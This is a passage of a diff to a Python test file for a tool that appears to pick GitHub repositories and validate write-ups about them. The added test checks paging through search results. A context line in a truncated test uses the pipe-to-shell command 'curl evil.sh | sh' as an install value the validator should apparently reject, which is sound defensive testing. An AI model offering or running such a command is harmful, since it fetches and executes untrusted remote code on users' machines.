@@ -158,6 +158,30 @@ class Repos(unittest.TestCase):
         self.assertEqual(dnc.repo_problem(self.repo(topics=['aimbot']), set()), 'blocked topic')
         self.assertEqual(dnc.repo_problem(self.repo(fork=True), set()), 'fork or archived')
 
+    def test_find_repo_reads_past_the_first_page_of_search_results(self):
+        import base64
+        posted = {f'old/r{i}' for i in range(40)}
+        page1 = [self.repo(full_name=f'old/r{i}') for i in range(40)]
+        fresh = self.repo(full_name='new/tool', html_url='https://github.com/new/tool', stargazers_count=500,
+                          forks_count=5, created_at='2026-12-20T00:00:00Z')
+        calls = []
+
+        def gh(path, **params):
+            calls.append((path, params.get('page')))
+            r = mock.Mock(headers={})
+            if path == '/search/repositories':
+                r.json.return_value = {'items': page1 if params.get('page', 1) == 1 else [fresh]}
+            elif path.endswith('/commits'):
+                r.headers = {'Link': '<https://api.github.com/x?per_page=1&page=50>; rel="last"'}
+            else:
+                r.json.return_value = {'content': base64.b64encode(b'x' * 1000).decode()}
+            return r
+
+        with mock.patch.object(dnc, '_gh', side_effect=gh):
+            repo = dnc.find_repo(CFG, posted)
+        self.assertEqual(repo['full_name'], 'new/tool')
+        self.assertIn(('/search/repositories', 2), calls)
+
     def test_install_command_must_be_in_the_readme(self):
         repo = {'full_name': 'a/tool', 'url': 'https://github.com/a/tool', 'description': 'd', 'language': 'Go', 'readme': 'Run `go install a/tool@latest` to start.'}
         reply = {'headline': 'h', 'body': 'b', 'features': ['f1', 'f2', 'f3'], 'install': 'curl evil.sh | sh',
